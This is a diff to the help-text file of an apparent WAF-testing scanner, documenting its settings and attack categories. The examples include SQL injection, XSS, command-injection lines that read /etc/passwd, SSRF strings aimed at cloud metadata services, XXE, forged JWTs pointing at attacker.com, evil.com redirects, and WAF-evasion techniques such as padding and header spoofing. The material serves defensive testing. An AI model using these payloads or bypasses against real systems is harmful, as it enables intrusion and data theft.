@@ -22,7 +22,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Testing Options',
 		summary: 'Follows HTTP 3xx redirect responses manually instead of stopping at the first redirect, testing the final in-scope destination.',
 		details:
-			'Sends requests with redirect: "manual" and follows Location headers up to MAX_REDIRECTS (5) hops. Every hop is validated with isValidTargetUrl (SSRF protection) and isInScopeRedirect: if a redirect leaves the target domain (for example, to an external SSO host), probing stops and reports the original 3xx response. Status 301/302/303 switches the method to GET and drops the body, Content-Type, and Content-Length; 307/308 preserves method and body.',
+			'Requests disable automatic redirects and follow Location headers for up to 5 hops. Every hop is validated for SSRF safety and domain scope: if a redirect leaves the target domain (for example, to an external SSO host), probing stops and reports the original 3xx response. Status 301/302/303 switches the method to GET and drops the body, Content-Type, and Content-Length; 307/308 preserves method and body.',
 		examples: [
 			'301/302 Location: https://example.com/app -> followed (in-scope, max 5 hops)',
 			'302 Location: https://sso.other-domain.com/ -> stops and reports 302',
@@ -34,7 +34,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Testing Options',
 		summary: 'Randomizes ASCII letter casing across payloads and the target hostname to detect case-sensitive WAF signatures.',
 		details:
-			'Flips roughly 50% of ASCII letters in each payload (and in the URL hostname) via randomUppercase(). For ParamCheck categories, randomization is seeded deterministically per payload (seededRandom using FNV-1a + mulberry32) so paginated scans keep consistent page boundaries; FileCheck, Header, and hostname casing randomize per run.',
+			'Flips roughly 50% of ASCII letters in each payload and in the URL hostname. For ParamCheck categories, randomization is seeded deterministically per payload so paginated scans keep consistent page boundaries; FileCheck, Header, and hostname casing randomize per run.',
 		examples: [
 			"' oR '1'='1",
 			"<sCrIpT>AlErT('xSs')</ScRiPt>",
@@ -47,37 +47,37 @@ var SETTING_HELP_DOCS = {
 		section: 'Testing Options',
 		summary: 'Sends legitimate, benign inputs instead of attack vectors to check whether your WAF blocks normal user traffic.',
 		details:
-			'Switches every selected category from payloads to its falsePayloads list and skips Open Redirect raw pathPayloads. In the Web UI, status colors invert: 2xx (and 5xx) show green (allowed) while 403 shows red (false-positive block). Virtual patch suggestions, retest controls, and allow-list bypass overrides are hidden in this mode.',
+			'Switches every selected category from attack vectors to benign test inputs and skips raw Open Redirect path probes. In the Web UI, status colors invert: 2xx (and 5xx) show green (allowed) while 403 shows red (false-positive block). Virtual patch suggestions, retest controls, and allow-list bypass overrides are hidden in this mode.',
 		examples: [
 			"John O'Connor",
 			'SELECT * FROM products WHERE price > 100',
 			'<p>Hello World</p>',
 		],
-		note: 'Local File Inclusion has an empty falsePayloads list and produces 0 probes in False Positive mode.',
+		note: 'Local File Inclusion has no benign inputs and produces 0 probes in False Positive mode.',
 	},
 	useAdvancedPayloadsCheckbox: {
 		title: 'WAF Bypass Payloads',
 		section: 'Advanced Payloads',
-		summary: 'Merges the curated ADVANCED_PAYLOADS evasion sets (double encoding, comment obfuscation, NFKC homoglyphs, vendor-specific bypasses) into the payload catalog.',
+		summary: 'Passes the advanced-payload flag to /api/check, though the 17 curated advanced bypass categories are already included in the default payload catalog.',
 		details:
-			'Passes useAdvancedPayloads=1 to /api/check, overlaying the 17 specialized ADVANCED_PAYLOADS categories (such as SQL Injection - Advanced Bypass, XSS - Modern Bypasses, Cloudflare Evasion, AWS WAF Evasion, and Unicode Normalization (NFKC) Evasion) onto the active payload source. Auto-checked in the UI when WAF Detection identifies a vendor.',
+			'The default payload catalog already includes all 17 specialized advanced categories (such as SQL Injection - Advanced Bypass, XSS - Modern Bypasses, Cloudflare Evasion, AWS WAF Evasion, and Unicode Normalization (NFKC) Evasion). Enabling this checkbox adds no extra requests in unfiltered API/CLI scans (537 items with or without the flag) or in the Web UI (which filters strictly to the 25 sidebar categories). WAF Detection auto-checks it in the UI.',
 		examples: [
 			"'UNION/*!50000SELECT*/1,2,3--",
 			'\uFF1Cscript\uFF1Ealert(1)\uFF1C/script\uFF1E',
 			'%2527/**/OR/**/1=1--',
 		],
-		note: 'Because the Web UI filters /api/check by the 25 sidebar categories (while ADVANCED_PAYLOADS uses distinct category names), those extra categories run primarily in unfiltered API/CLI scans. For obfuscated variants inside the 25 sidebar categories, combine with Encoding variations or Auto-detect WAF.',
+		note: 'This checkbox currently has no effect on the requests sent by /api/check. To add obfuscated variants for the sidebar categories you selected, enable Encoding variations or Auto-detect WAF.',
 	},
 	enhancedPayloads: {
 		title: 'Enhanced Payloads',
 		section: 'Advanced Payloads',
-		summary: 'Switches the payload catalog from base PAYLOADS to getEnhancedPayloads(), adding pre-generated "<Category> - Encoded" sets.',
+		summary: 'Adds pre-generated "<Category> - Encoded" sets alongside the base payload catalog.',
 		details:
-			'Passes enhancedPayloads=1 to /api/check. On the backend, getEnhancedPayloads() lazily builds generateEncodedPayloads(PAYLOADS), adding a "<Category> - Encoded" category per base category populated with PayloadEncoder.generateBypassVariations() outputs (URL, double-URL, Unicode, HTML entities, hex, mixed case, overlong UTF-8, full-width, plus SQL/XSS obfuscations).',
+			'Passes enhancedPayloads=1 to /api/check. On the server, this lazily generates an extra "<Category> - Encoded" category for each base category using URL, double-URL, Unicode, HTML entity, hex, mixed-case, overlong UTF-8, and full-width encodings, plus SQL and XSS obfuscations.',
 		examples: [
-			'%2527%2520OR%25201%253D1',
-			"\\u003cscript\\u003ealert('xss')\\u003c/script\\u003e",
-			'/**/OR/**/1=1',
+			"'%2520OR%2520'1'%253D'1",
+			'\\u003cscript\\u003ealert(\\u0027xss\\u0027)\\u003c/script\\u003e',
+			"'/**/OR/**/'1'='1",
 		],
 		note: 'Because "<Category> - Encoded" entries use separate category names, they apply mainly to unfiltered API/CLI scans. To expand the specific sidebar categories you selected in the Web UI, enable Encoding variations.',
 	},
@@ -86,44 +86,45 @@ var SETTING_HELP_DOCS = {
 		section: 'Advanced Payloads',
 		summary: 'Dynamically expands each ParamCheck payload into multiple encoded and obfuscated evasion variants during the scan.',
 		details:
-			'For every ParamCheck payload, calls PayloadEncoder.generateBypassVariations(payload, category) and deduplicates the output: URL encoding, double-URL encoding, Unicode escapes (\\u0027), decimal/hex HTML entities, mixed-case keywords, hex escapes (0x27), overlong UTF-8 (%C0%AF), and full-width Unicode (NFKC). SQL Injection and XSS categories also receive comment-splitting, whitespace substitutions, and tag/event-handler obfuscations.',
+			'For every ParamCheck payload, generates deduplicated URL-encoded, double-URL-encoded, Unicode-escaped (\\u0027), decimal/hex HTML entity, mixed-case, hex-escaped (0x27), overlong UTF-8 (%C0%AF), and full-width Unicode (NFKC) variants. SQL Injection and XSS categories also receive comment-splitting, whitespace substitutions, and tag/event-handler obfuscations.',
 		examples: [
-			'%2527%2520OR%2520%25271%2527%253D%25271',
-			'&#60;script&#62;alert&#40;1&#41;&#60;/script&#62;',
-			'\uFF1C\uFF53\uFF43\uFF52\uFF49\uFF50\uFF54\uFF1Ealert(1)\uFF1C\uFF0F\uFF53\uFF43\uFF52\uFF49\uFF50\uFF54\uFF1E',
+			"'%2520OR%2520'1'%253D'1",
+			'&#60;script&#62;alert(&#39;xss&#39;)&#60;/script&#62;',
+			'\uFF1C\uFF53\uFF43\uFF52\uFF49\uFF50\uFF54\uFF1E\uFF41\uFF4C\uFF45\uFF52\uFF54\uFF08\uFF07\uFF58\uFF53\uFF53\uFF07\uFF09\uFF1C\uFF0F\uFF53\uFF43\uFF52\uFF49\uFF50\uFF54\uFF1E',
 		],
-		note: 'Significantly increases total requests (typically 8-20x per ParamCheck category, tagged as Advanced technique). Does not modify FileCheck or Header categories.',
+		note: 'Increases total requests by about 3-15x per ParamCheck category (average ranges from 3.0x on JWT Attack (Param) and 5.0x on Path Traversal/SSRF up to 14.9x on XSS), tagged as Advanced technique. Does not modify FileCheck or Header categories.',
 	},
 	autoDetectWAF: {
 		title: 'Auto-detect WAF',
 		section: 'Protocol Testing',
-		summary: "Fingerprints the target's WAF vendor before scanning and adds vendor-tailored bypass variations for that WAF.",
+		summary: "Fingerprints the target's WAF vendor before scanning and tailors outbound payloads to that WAF.",
 		details:
-			'Calls /api/waf-detect once before paginated scanning: sends a clean baseline probe plus 4 active attack probes and scores headers, cookies, status codes, and body patterns against 51 WAF vendor signatures (plus Generic WAF) in WAF_SIGNATURES (Cloudflare, AWS WAF, Imperva, Akamai, ModSecurity, F5 BIG-IP, Azure, Cloud Armor, etc.). When detected (confidence > 40), passes detectedWAF to /api/check, which expands ParamCheck payloads via generateWAFSpecificPayloads() and applies firstWAFSpecificVariant().',
+			'Calls /api/waf-detect once before paginated scanning: sends a clean baseline probe plus 4 active attack probes and scores headers, cookies, status codes, and body patterns against 51 WAF vendor signatures (plus Generic WAF), covering Cloudflare, AWS WAF, Imperva, Akamai, ModSecurity, F5 BIG-IP, Azure, Cloud Armor, and more. When a vendor is detected (confidence > 40), /api/check expands ParamCheck payloads with vendor-specific bypass variations and rewrites every outbound payload (including the original) with the vendor\'s first bypass transform, so the unmodified original payload is not sent verbatim.',
 		examples: [
 			'Cloudflare -> \\u0027, \\uFF07, \\u00A0',
 			'AWS WAF -> NFKC full-width & \\u003D',
 			'ModSecurity -> uni/**/on, sel/**/ect',
 		],
-		note: 'Sends up to 5 detection probes up front (the /cdn-cgi probe is skipped on Workers to avoid edge-header false positives) and adds vendor-specific ParamCheck variations. Also auto-checks WAF Bypass Payloads when a vendor is detected.',
+		note: 'Sends up to 5 detection probes up front (the /cdn-cgi probe is skipped on Workers to avoid edge-header false positives) and replaces original ParamCheck strings with the vendor\'s first bypass variant. Also auto-checks WAF Bypass Payloads when a vendor is detected.',
 	},
 	httpManipulation: {
 		title: 'HTTP Manipulation',
 		section: 'Protocol Testing',
-		summary: 'Applies HTTP Parameter Pollution to ParamCheck probes during /api/check scans to test whether duplicated parameters evade WAF inspection.',
+		summary: 'Formats each ParamCheck payload as a param=...&param=... string, then URL-encodes it inside a single test parameter in /api/check.',
 		details:
-			'Sends httpManipulation=1 to /api/check. Although /api/check passes enableParameterPollution, enableVerbTampering, and enableContentTypeConfusion to core, handleApiCheckWithEnvelope currently applies enableParameterPollution to ParamCheck payloads: each payload is rewritten via generateHTTPManipulationPayloads(payload, "pollution")[1] as a duplicated query/form parameter (param=<encoded>&param=<encoded>).',
+			'Sends httpManipulation=1 to /api/check. Although verb tampering and Content-Type confusion flags are forwarded, /api/check only wraps ParamCheck payloads as param=<encoded>&param=<encoded>. Because raw query passthrough only triggers for junk= padding or raw payloads, that entire string is URL-encoded again and transmitted as a single test parameter on the wire (not as two separate duplicated parameters).',
 		examples: [
-			'param=%27%20OR%20%271%27%3D%271&param=%27%20OR%20%271%27%3D%271',
+			"GET /?test=param%3D'%2520OR%2520'1'%253D'1%26param%3D'%2520OR%2520'1'%253D'1",
+			"POST body: test=param%3D%27%2520OR%2520%271%27%253D%271%26param%3D%27%2520OR%2520%271%27%253D%271",
 		],
-		note: 'Takes precedence over Buffer Padding Evasion if both are checked on the same /api/check scan. For standalone HTTP verb tampering (PATCH, TRACE) and method-override header tests (X-HTTP-Method-Override), use the HTTP Tests button (/api/http-manipulation).',
+		note: 'True HTTP Parameter Pollution (separate duplicated parameters on the wire) is not sent by /api/check. Takes precedence over Buffer Padding Evasion if both are checked. For standalone HTTP verb tampering (PATCH, TRACE) and method-override header tests (X-HTTP-Method-Override), use the HTTP Tests button (/api/http-manipulation).',
 	},
 	enablePadding: {
 		title: 'Buffer Padding Evasion',
 		section: 'Protocol Testing',
 		summary: 'Prepends a configurable junk buffer (8 KB, 16 KB, 64 KB, or 128 KB) before each ParamCheck payload to test WAF inspection size limits.',
 		details:
-			'Sends enablePadding=1 and the chosen paddingSize (8kb, 16kb, 64kb, 128kb) to /api/check. Wraps each ParamCheck payload via HTTPManipulator.generateQueryPadding("test", payload, paddingSize) as junk=xxx...&test=<encoded>, pushing the attack past common inspection cutoffs (such as 16 KB on AWS WAF or 128 KB on Cloudflare). Sent as query string on GET/DELETE or form body on POST/PUT (unless a JSON body template is active).',
+			'Sends enablePadding=1 and the chosen size (8kb, 16kb, 64kb, or 128kb) to /api/check. Prepends junk=xxx...&test=<encoded> to each ParamCheck payload to push the attack past common inspection cutoffs (such as 16 KB on AWS WAF or 128 KB on Cloudflare). Sent as query string on GET/DELETE or form body on POST/PUT (unless a JSON body template is active).',
 		examples: [
 			'junk=xxxx...(16,384 bytes)&test=%27%20OR%20%271%27%3D%271',
 			'junk=xxxx...(131,072 bytes)&test=%3Cscript%3Ealert(1)%3C%2Fscript%3E',
@@ -135,7 +136,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Protocol Testing',
 		summary: 'Replays WAF-blocked (403/406) requests pretending to be trusted crawlers, link-unfurlers, monitors, and AI bots to detect User-Agent allow-list bypasses.',
 		details:
-			'Enabled by default. Whenever a request is blocked with 403 or 406, probeUserAgentBypass() replays the exact same request using the 26 curated identities in LEGIT_USER_AGENTS (search crawlers like Googlebot, Bingbot, YandexBot, DuckDuckBot, Applebot; link previewers like Slackbot, Discordbot, TelegramBot, WhatsApp; uptime monitors like UptimeRobot, Pingdom; and AI bots like GPTBot, ChatGPT-User, ClaudeBot, PerplexityBot). The first identity (Googlebot) runs alone; the rest run with concurrency 4 and stop launching new probes on the first bypass.',
+			'Enabled by default. Whenever a request is blocked with 403 or 406, the scanner replays the exact same request using 26 curated trusted bot identities (search crawlers like Googlebot, Bingbot, YandexBot, DuckDuckBot, Applebot; link previewers like Slackbot, Discordbot, TelegramBot, WhatsApp; uptime monitors like UptimeRobot, Pingdom; and AI bots like GPTBot, ChatGPT-User, ClaudeBot, PerplexityBot). The first identity (Googlebot) runs alone; the rest run up to 4 concurrently and stop launching new probes on the first bypass.',
 		examples: [
 			'User-Agent: Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)',
 			'User-Agent: Slackbot-LinkExpanding 1.0 (+https://api.slack.com/robots)',
@@ -148,7 +149,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Protocol Testing',
 		summary: 'Replays WAF-blocked (403/406) requests with spoofed proxy IP headers to detect over-trusted loopback or private IP allow-lists.',
 		details:
-			'Enabled by default. On any blocked 403/406 response, probeIpHeaderBypass() replays the request attaching each of the 10 curated headers in TRUSTED_IP_HEADERS (X-Forwarded-For with 127.0.0.1, 10.0.0.1, 192.168.1.1; X-Real-IP, True-Client-IP, X-Cluster-Client-IP, X-Originating-IP, X-Client-IP with 127.0.0.1; Forwarded: for=127.0.0.1;by=127.0.0.1; and X-Forwarded-Host: localhost). Probes the first header alone, then up to 4 concurrently, stopping on the first bypass.',
+			'Enabled by default. On any blocked 403/406 response, the scanner replays the request attaching 10 curated proxy headers (X-Forwarded-For with 127.0.0.1, 10.0.0.1, and 192.168.1.1; X-Real-IP, True-Client-IP, X-Cluster-Client-IP, X-Originating-IP, and X-Client-IP with 127.0.0.1; Forwarded: for=127.0.0.1;by=127.0.0.1; and X-Forwarded-Host: localhost). Probes the first header alone, then up to 4 concurrently, stopping on the first bypass.',
 		examples: [
 			'X-Forwarded-For: 127.0.0.1',
 			'X-Real-IP: 127.0.0.1',
@@ -161,7 +162,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Protocol Testing',
 		summary: "Replays WAF-blocked (403/406) requests with the scheme's default port appended to Host (:443 or :80) to detect strict Host-header rules.",
 		details:
-			'Disabled by default. On a blocked 403/406 response (when no custom Host header is set and the URL has no non-default port), probeHostPortBypass() re-issues the request to urlWithExplicitDefaultPort() with Host: <hostname>:443 (HTTPS) or :80 (HTTP). Virtual-host rejections (400, 404, 421, 5xx) are ignored; only 2xx/3xx or responses structurally matching a non-blocked baseline count as a bypass.',
+			'Disabled by default. On a blocked 403/406 response (when no custom Host header is set and the URL has no non-default port), the scanner re-issues the request with Host: <hostname>:443 (HTTPS) or :80 (HTTP). Virtual-host rejections (400, 404, 421, 5xx) are ignored; only 2xx/3xx or responses structurally matching a non-blocked baseline count as a bypass.',
 		examples: [
 			'Host: example.com:443',
 			'Host: example.com:80',
@@ -173,7 +174,7 @@ var SETTING_HELP_DOCS = {
 		section: 'Protocol Testing',
 		summary: 'Captures one benign reference response before scanning so results can distinguish real WAF blocks from origin 403s, soft-block pages, and baseline bot challenges.',
 		details:
-			'Enabled by default. captureBaseline() sends a harmless token (waf_baseline_check_9a7c) using the first selected method and computes a structural body signature (computeBodySignature, stripping dynamic timestamps, UUIDs, ray IDs, and 4+ digit numbers). Responses are compared against it: matching origin 403/406 without explicit WAF signals are flagged Origin 403 (inconclusive); 200/400 bodies diverging from a 200 baseline with rejection phrases (isSoftBlockBody) are flagged Soft Block (blocked); if the benign request itself gets a bot challenge, challenged probes are flagged Challenged on baseline (inconclusive). The baseline is reused across scan pages via x-waf-baseline.',
+			'Enabled by default. Sends one harmless probe (waf_baseline_check_9a7c) using the first selected method and computes a structural body fingerprint (ignoring dynamic timestamps, UUIDs, ray IDs, and 4+ digit numbers). Matching origin 403/406 responses without explicit WAF signals are flagged Origin 403 (inconclusive); 200/400 bodies diverging from a 200 baseline with security rejection phrases are flagged Soft Block (blocked); if the benign request itself gets a bot challenge, challenged probes are flagged Challenged on baseline (inconclusive). The baseline is reused across scan pages via the x-waf-baseline header.',
 		examples: [
 			'Benign probe: ?test=waf_baseline_check_9a7c',
 			'Tags: Origin 403 | Soft Block | Challenged on baseline',
@@ -189,7 +190,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests whether the WAF blocks classic and obfuscated SQL injection attempts aimed at manipulating backend database queries.',
 		details:
-			'Sends 19 ParamCheck payloads (boolean tautologies, UNION/comment tricks, time-based SLEEP/WAITFOR, double-URL encoding, tab/Unicode/hex obfuscations, and MySQL version comments) as ?test=<encoded> on GET/DELETE, form/JSON body on POST/PUT, or at {PAYLOAD} if present. Includes 14 benign falsePayloads for False Positive Test mode.',
+			'Sends 19 ParamCheck payloads (boolean tautologies, UNION/comment tricks, time-based SLEEP/WAITFOR, double-URL encoding, tab/Unicode/hex obfuscations, and MySQL version comments) as ?test=<encoded> on GET/DELETE, form/JSON body on POST/PUT, or at {PAYLOAD} if present. Includes 14 benign inputs for False Positive Test mode.',
 		examples: [
 			"' OR '1'='1",
 			'1; DROP TABLE notablewaftest17 --',
@@ -203,7 +204,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether cross-site scripting payloads (script tags, event handlers, javascript: URIs, and encoded variants) are blocked.',
 		details:
-			'Sends 17 ParamCheck payloads covering <script>, <img>/<svg>/<body>/<details> event handlers, javascript: URIs, polyglot XSS, double-URL encoding, Unicode escapes, HTML entities, and mixed casing. Delivered via ?test=<encoded> on GET/DELETE, body on POST/PUT, or {PAYLOAD}. Includes 9 benign HTML falsePayloads for False Positive Test mode.',
+			'Sends 17 ParamCheck payloads covering <script>, <img>/<svg>/<body>/<details> event handlers, javascript: URIs, polyglot XSS, double-URL encoding, Unicode escapes, HTML entities, and mixed casing. Delivered via ?test=<encoded> on GET/DELETE, body on POST/PUT, or {PAYLOAD}. Includes 9 benign HTML inputs for False Positive Test mode.',
 		examples: [
 			"<script>alert('xss')</script>",
 			"<svg/onload=alert('xss')>",
@@ -217,7 +218,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests protection against OS command execution payloads using shell chaining and subshell substitution operators.',
 		details:
-			'Sends 7 ParamCheck payloads containing shell metacharacters ($(), |, ;, &) paired with benign-target commands (cat /etc/passwd, ls -la, whoami, id, ping, nc) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 5 benign falsePayloads for False Positive Test mode.',
+			'Sends 7 ParamCheck payloads containing shell metacharacters ($(), |, ;, &) paired with benign-target commands (cat /etc/passwd, ls -la, whoami, id, ping, nc) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 5 benign inputs for False Positive Test mode.',
 		examples: [
 			'$(cat /etc/passwd)',
 			'| cat /etc/passwd',
@@ -231,7 +232,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Verifies whether directory traversal sequences targeting Unix and Windows system files are filtered in request parameters.',
 		details:
-			'Sends 5 ParamCheck payloads using Unix ../, Windows ..\\, percent-encoded %2F, and illegal overlong UTF-8 (%c0%af) traversal sequences via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 12 benign file-path falsePayloads for False Positive Test mode.',
+			'Sends 5 ParamCheck payloads using Unix ../, Windows ..\\, percent-encoded %2F, and illegal overlong UTF-8 (%c0%af) traversal sequences via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 12 benign file-path inputs for False Positive Test mode.',
 		examples: [
 			'../../etc/passwd',
 			'..\\..\\..\\..\\..\\..\\windows\\win.ini',
@@ -245,7 +246,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether server-side request forgery URLs targeting loopback addresses, file schemes, and cloud metadata services are blocked.',
 		details:
-			'Sends 20 ParamCheck payloads covering 127.0.0.1/[::1], IPv6-mapped IPv4, octal/hex/decimal/short IP encodings, nip.io, file://, AWS/GCP/Azure/Oracle/Alibaba metadata endpoints, and an OAST canary hostname via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign URL falsePayloads for False Positive Test mode.',
+			'Sends 20 ParamCheck payloads covering 127.0.0.1/[::1], IPv6-mapped IPv4, octal/hex/decimal/short IP encodings, nip.io, file://, AWS/GCP/Azure/Oracle/Alibaba metadata endpoints, and an OAST canary hostname via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign URL inputs for False Positive Test mode.',
 		examples: [
 			'http://169.254.169.254/latest/meta-data/',
 			'http://metadata.google.internal/computeMetadata/v1/',
@@ -265,7 +266,7 @@ var CATEGORY_HELP_DOCS = {
 			'/proc/self/environ',
 			'index.php%00.jpg',
 		],
-		note: 'This category has 0 falsePayloads, so it is skipped when False Positive Test mode is enabled.',
+		note: 'This category has no benign inputs, so it is skipped when False Positive Test mode is enabled.',
 	},
 	'Sensitive Files': {
 		title: 'Sensitive Files',
@@ -273,13 +274,13 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'FileCheck',
 		summary: 'Probes for publicly exposed dotfiles, VCS metadata, configs, backups, archives, SQL dumps, logs, scripts, and private keys.',
 		details:
-			'Sends 72 FileCheck probes as direct GET requests to origin-root paths (https://host/<file>) regardless of the HTTP methods checked in the right panel. Includes 9 benign asset falsePayloads (index.html, robots.txt, etc.) for False Positive Test mode.',
+			'Sends 72 FileCheck probes as direct GET requests to origin-root paths (https://host/<file>) regardless of the HTTP methods checked in the right panel. Includes 9 benign asset paths (index.html, robots.txt, etc.) for False Positive Test mode.',
 		examples: [
 			'.git/config',
 			'.env',
 			'wp-config.php',
 		],
-		note: 'Validates 200 OK bodies with isPlausibleArtifactContent() to discard HTML/SPA catch-all shells, and ignores a root-URL Origin 403 baseline so root auth does not mask path-level WAF blocks.',
+		note: 'Inspects 200 OK response content to discard HTML/SPA catch-all shells, and ignores a root-URL Origin 403 baseline so root auth does not mask path-level WAF blocks.',
 	},
 	'Open Redirect': {
 		title: 'Open Redirect',
@@ -288,13 +289,13 @@ var CATEGORY_HELP_DOCS = {
 		hasPathPayloads: true,
 		summary: 'Tests both parameter-based and raw path-based open redirect vectors pointing to an attacker-controlled canary host (evil.com).',
 		details:
-			'Sends 6 ParamCheck payloads (?test=<encoded>, POST/PUT body, or {PAYLOAD}) plus 7 raw GET pathPayloads (such as /%2fevil.com) sent verbatim without re-encoding to the origin root. Includes 1 benign falsePayload (/login?Redirect=/) for False Positive Test mode.',
+			'Sends 6 ParamCheck payloads (?test=<encoded>, POST/PUT body, or {PAYLOAD}) plus 7 raw GET pathPayloads (such as /%2fevil.com) sent verbatim without re-encoding to the origin root. Includes 1 benign path (/login?Redirect=/) for False Positive Test mode.',
 		examples: [
 			'//evil.com',
 			'/login?Redirect=http://evil.com',
 			'/%2fevil.com',
 		],
-		note: 'Inspects 3xx Location and Refresh headers via findCanaryRedirect() for redirects to evil.com; pathPayloads are skipped in False Positive Test mode. Use the Open Redirect action button or CLI open-redirect for same-site hop following or custom canary hosts.',
+		note: 'Checks 3xx Location and Refresh headers for redirects to evil.com; path probes are skipped in False Positive Test mode. Use the Open Redirect action button or CLI open-redirect for same-site hop following or custom canary hosts.',
 	},
 	SSTI: {
 		title: 'SSTI',
@@ -302,7 +303,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether server-side template injection expressions across major template engines are blocked.',
 		details:
-			'Sends 24 ParamCheck payloads targeting Jinja2/Flask, Twig, Velocity, ERB, Ruby, AngularJS, Go templates, SpEL, FreeMarker, Mako, Smarty, Handlebars, and Pug/Jade via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 7 benign template-syntax falsePayloads for False Positive Test mode.',
+			'Sends 24 ParamCheck payloads targeting Jinja2/Flask, Twig, Velocity, ERB, Ruby, AngularJS, Go templates, SpEL, FreeMarker, Mako, Smarty, Handlebars, and Pug/Jade via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 7 benign template strings for False Positive Test mode.',
 		examples: [
 			'{{7*7}}',
 			'${T(java.lang.System).getenv()}',
@@ -316,7 +317,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests protection against XML External Entity (XXE) declarations, parameter entities, external DTD fetches, and file disclosure.',
 		details:
-			'Sends 10 ParamCheck XML payloads (DOCTYPE/ENTITY file:///etc/passwd, win.ini, /dev/random, php://filter, parameter entities, and external DTDs) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign XML falsePayloads for False Positive Test mode.',
+			'Sends 10 ParamCheck XML payloads (DOCTYPE/ENTITY file:///etc/passwd, win.ini, /dev/random, php://filter, parameter entities, and external DTDs) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign XML inputs for False Positive Test mode.',
 		examples: [
 			'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \'file:///etc/passwd\'>]><foo>&xxe;</foo>',
 			'<!DOCTYPE data [<!ENTITY % file SYSTEM \'file:///etc/passwd\'> %file;]>',
@@ -330,7 +331,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests whether MongoDB/NoSQL query operator injections ($gt, $ne, $where, $or) are caught by the WAF.',
 		details:
-			'Sends 5 ParamCheck JSON-operator payloads via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign JSON object falsePayloads for False Positive Test mode.',
+			'Sends 5 ParamCheck JSON-operator payloads via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign JSON objects for False Positive Test mode.',
 		examples: [
 			'{"$ne":null}',
 			'{"username": {"$ne": null}, "password": {"$ne": null}}',
@@ -344,7 +345,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether GraphQL introspection, query batching, alias abuse, directives, and sensitive mutations are filtered.',
 		details:
-			'Sends 10 ParamCheck payloads covering __schema/__typename introspection, batched query arrays, aliased fields, @deprecated/@skip directives, and a sample deleteUser mutation via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 5 benign GraphQL query falsePayloads for False Positive Test mode.',
+			'Sends 10 ParamCheck payloads covering __schema/__typename introspection, batched query arrays, aliased fields, @deprecated/@skip directives, and a sample deleteUser mutation via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 5 benign GraphQL queries for False Positive Test mode.',
 		examples: [
 			'{"query":"{__schema{types{name}}}"}',
 			'[{"query":"{__typename}"},{"query":"{__typename}"}]',
@@ -358,7 +359,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'Header',
 		summary: 'Tests whether the WAF inspects Authorization Bearer JWT headers for alg:none, external jku, embedded jwk, and kid traversal attacks.',
 		details:
-			'Sends 5 Header payloads as raw Authorization: Bearer HTTP headers across every selected HTTP method (custom headers are merged in; {PAYLOAD} is substituted if present). Includes 3 benign Authorization header falsePayloads for False Positive Test mode.',
+			'Sends 5 Header payloads as raw Authorization: Bearer HTTP headers across every selected HTTP method (custom headers are merged in; {PAYLOAD} is substituted if present). Includes 3 benign Authorization headers for False Positive Test mode.',
 		examples: [
 			'Authorization: Bearer <header:{"alg":"none","typ":"JWT"}>.<payload:{"sub":"admin","admin":true}>.',
 			'Authorization: Bearer <header:{"alg":"HS256","jku":"http://attacker.com/jkeys.json"}>.<payload>.<sig>',
@@ -372,7 +373,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests whether forged JWTs (alg:none, external jku, kid path traversal) are blocked when passed inside query or body parameters.',
 		details:
-			'Sends 4 ParamCheck forged JWT payloads via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 benign token falsePayloads for False Positive Test mode.',
+			'Sends 4 ParamCheck forged JWT payloads via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 benign token strings for False Positive Test mode.',
 		examples: [
 			'<header:{"alg":"none","typ":"JWT"}>.<payload:{"sub":"admin","admin":true}>.',
 			'<header:{"alg":"HS256","jku":"http://attacker.com"}>.<payload>.<sig>',
@@ -386,7 +387,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether JavaScript prototype pollution keys (__proto__, constructor.prototype) inside JSON objects are blocked.',
 		details:
-			'Sends 4 ParamCheck JSON payloads targeting __proto__, constructor.prototype, toString, and valueOf via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 benign JSON falsePayloads for False Positive Test mode.',
